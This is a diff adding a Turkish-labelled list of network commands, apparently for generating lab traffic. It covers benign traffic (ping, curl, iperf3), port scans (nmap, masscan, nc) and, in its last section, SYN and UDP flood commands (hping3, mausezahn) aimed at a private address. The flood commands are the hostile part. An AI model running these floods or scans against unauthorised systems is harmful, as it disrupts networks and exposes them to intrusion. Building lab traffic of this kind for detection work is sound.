@@ -1,0 +1,36 @@
+NORMAL AĞ TRAFİĞİ KOMUTLARI ************************************
+
+ping -c 5 192.168.31.1              
+
+traceroute -n 192.168.31.1          
+
+curl -s https://www.google.com > /dev/null    
+wget -q -O /dev/null https://www.google.com
+
+iperf3 -s -D                    
+iperf3 -c 127.0.0.1 -t 3
+
+ITGRecv & 
+ITGSend -a 127.0.0.1 -rp 8999 -t 1000   
+
+
+
+
+PORT TARAMA VE KEŞİF KOMUTLARI ************************************
+
+sudo nmap -sS -Pn -p 1-1000 192.168.31.1  
+
+sudo masscan 192.168.31.1 -p1-500 --rate=1000 --interface wlan0 
+
+nc -zv -w 1 192.168.31.1 20-90  
+
+
+
+
+
+DOS / DDOS SAALDIRI KOMUTLARI ************************************
+
+sudo hping3 --flood -S -p -k 80 192.168.31.1  
+
+sudo mausezahn wlan0 -t udp "dp=80" -c 20000 -d 1us -B 192.168.31.1
+
